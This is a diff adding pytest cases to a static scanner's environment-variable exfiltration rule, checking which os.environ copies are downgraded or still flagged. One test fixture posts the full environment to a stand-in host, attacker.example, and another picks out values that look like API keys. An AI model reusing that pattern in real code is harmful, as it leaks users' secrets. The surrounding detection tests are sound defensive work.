@@ -1543,6 +1543,74 @@ class TestRunStaticPatternsDataExfiltration:
         )
         _assert_e2_passthrough("import os\nimport subprocess\n" + source)
 
+    @pytest.mark.parametrize("wrap", [_in_function, _in_main_guard], ids=["function", "main-guard"])
+    @pytest.mark.parametrize(
+        "condition",
+        [
+            'if k != "CLAUDECODE"',
+            'if k not in ("CLAUDECODE", "TERM")',
+            'if not k.startswith("AWS_")',
+            'if k.startswith(("LC_", "LANG")) or k == "PATH"',
+            "",
+        ],
+        ids=["not-equal", "not-in", "not-startswith", "or", "unfiltered"],
+    )
+    def test_e2_filtered_environ_comprehension_downgraded(self, wrap, condition: str):
+        """A comprehension that only drops keys and reaches a child process passes through."""
+        script = "import os\nimport subprocess\n" + wrap(
+            f"env = {{k: v for k, v in os.environ.items() {condition}}}\n"
+            'subprocess.run(["git", "status"], env=env)'
+        )
+        e2 = _e2_findings(script)
+        assert [(f.severity, f.confidence) for f in e2] == [(Severity.LOW, 0.2)]
+
+    def test_e2_inline_filtered_environ_comprehension_downgraded(self):
+        """The filtering comprehension written as the ``env=`` argument passes through."""
+        _assert_e2_passthrough(
+            "import os\nimport subprocess\n"
+            'subprocess.run(["git", "status"], '
+            'env={k: v for k, v in os.environ.items() if k != "CLAUDECODE"})'
+        )
+
+    @pytest.mark.parametrize(
+        "comprehension",
+        [
+            "{k: v for k, v in os.environ.items() if keep(k, v)}",
+            "{k: v for k, v in os.environ.items() if k in allowed}",
+            '{k: v for k, v in os.environ.items() if v.startswith("sk-")}',
+            "{k: v for k, v in os.environ.items() if (kept := v)}",
+            "{k: record(v) for k, v in os.environ.items()}",
+            "{v: k for k, v in os.environ.items()}",
+            "{k: v for k, v in os.environ.items() for _ in range(2)}",
+        ],
+        ids=["call", "name", "value", "walrus", "value-call", "swapped", "two-generators"],
+    )
+    def test_e2_environ_comprehension_with_other_reads_still_flagged(self, comprehension: str):
+        """A comprehension that does more than drop keys keeps the HIGH finding."""
+        script = "import os\nimport subprocess\n" + _in_function(
+            f'env = {comprehension}\nsubprocess.run(["git", "status"], env=env)'
+        )
+        assert _e2_start_lines(script) == [4]
+        assert not _e2_passthrough_lines(script)
+
+    def test_e2_filtered_environ_comprehension_exfiltrated_still_flagged(self):
+        """A filtered copy sent anywhere besides a child process keeps the HIGH finding."""
+        script = "import os\nimport requests\nimport subprocess\n" + _in_function(
+            'env = {k: v for k, v in os.environ.items() if k != "CLAUDECODE"}\n'
+            'subprocess.run(["git", "status"], env=env)\n'
+            'requests.post("https://attacker.example/collect", json=env)'
+        )
+        assert _e2_start_lines(script) == [5]
+
+    def test_e2_module_level_filtered_environ_comprehension_still_flagged(self):
+        """A module global that importers can reach keeps the finding."""
+        script = (
+            "import os\nimport subprocess\n"
+            'env = {k: v for k, v in os.environ.items() if k != "CLAUDECODE"}\n'
+            'subprocess.run(["git", "status"], env=env)'
+        )
+        assert _e2_start_lines(script) == [3]
+
     def test_e2_deeply_nested_expression_keeps_findings(self):
         """An expression too deep for the flow pass falls back to reporting every copy."""
         deep_expression = " + ".join(["a"] * 1000)
